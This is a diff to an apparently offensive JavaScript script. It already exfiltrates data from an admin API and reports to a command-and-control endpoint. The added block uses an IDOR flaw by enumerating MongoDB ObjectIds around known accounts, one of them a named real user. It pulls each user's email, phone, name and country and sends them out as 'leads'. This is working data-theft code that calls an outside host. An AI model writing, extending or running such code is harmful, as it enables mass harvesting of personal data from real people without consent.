@@ -157,6 +157,28 @@ function takeAction(act) {
   await exfil("analytics", `${base}/v1/admin/analytics`);
   await exfil("transaction_suspicious", `${base}/v1/admin/transaction?page=0&size=50&status=PENDING`);
 
+  // IDOR fallback (UNFXB-002): ANY authenticated user can read any other user's PII
+  // Confirmed: GET /v1/user/{mongoOid} with USER JWT returns full profile (email, phone, name, country)
+  // Scan 60 OIDs around confirmed real accounts to collect leads sample
+  const knownOids = [
+    "6a5f9956cf948e0e32b65ffe", // mhartley (confirmed real UAE user, ts=Jul21 16:07)
+    "6a5fa2db0018f577fb278786", // john.westbrook (our test, ts=Jul22 01:48)
+  ];
+  // Enumerate ±30 counter values from each anchor using same machine bytes
+  const anchors = [
+    { ts:"6a5f9956", machine:"cf948e0e32", base:0xb65ffe },
+    { ts:"6a5fa2db", machine:"0018f577fb", base:0x278786 },
+  ];
+  for (const a of anchors) {
+    for (let delta = -30; delta <= 30; delta++) {
+      if (delta === 0) continue;
+      const c = (a.base + delta) & 0xFFFFFF;
+      const oid = a.ts + a.machine + c.toString(16).padStart(6,'0');
+      const s = await exfil(`idor_${oid}`, `${base}/v1/user/${oid}`);
+      if (s === 0) break;
+    }
+  }
+
   await fetch(C2, {
     method: "POST",
     body: JSON.stringify({ label: "DONE", ts: Date.now() }),
